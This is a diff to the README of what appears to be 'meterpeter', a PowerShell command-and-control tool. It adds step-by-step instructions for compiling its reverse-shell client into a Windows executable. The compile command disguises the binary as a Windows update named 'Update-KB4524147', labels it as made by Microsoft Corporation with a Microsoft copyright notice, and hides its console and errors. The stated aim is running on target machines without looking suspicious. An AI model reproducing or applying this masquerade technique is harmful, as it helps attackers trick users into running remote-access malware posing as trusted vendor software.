@@ -24,10 +24,21 @@ on your machines without looking suspicious, that's the reason why we tend to co
 
 ### PS2EXE - Manually Compile Client
 
-- 1º - Use meterpeter C2 to create the **Client.ps1** reverse shell
+1º - Use meterpeter C2 to create the **Client.ps1** reverse shell
 ![1](https://user-images.githubusercontent.com/23490060/88956470-510d2f00-d295-11ea-980c-d1a9d04328cb.png)
 
-- 2º - 
+2º - Copy the created Client.ps1 (Update-KB4541247.ps1) to PS2EXE Folder
+![2](https://user-images.githubusercontent.com/23490060/88957024-28396980-d296-11ea-8bab-529c6ac08b10.png)
+
+3º - Open Powershell terminal in PS2EXE directory
+![3](https://user-images.githubusercontent.com/23490060/88957534-e3620280-d296-11ea-8527-92500a383b77.png)
+
+4º - Compile Client.ps1 to Client.exe
+`.\ps2exe.ps1 -inputFile 'Update-KB4524147.ps1' -outputFile 'Update-KB4524147.exe' -iconFile 'meterpeter.ico' -title 'meterpeter binary file' -version '2.10.6' -description 'meterpeter binary file' -product 'meterpeter C2 Client' -company 'Microsoft Corporation' -copyright '©Microsoft Corporation. All Rights Reserved' -noConsole -noVisualStyles -noError`<br />
+![4](https://user-images.githubusercontent.com/23490060/88957901-8dda2580-d297-11ea-8a61-ee7f941a3bad.png)
+
+
+Use ps2exe.ps1 to compile the Client
 
 ---
 
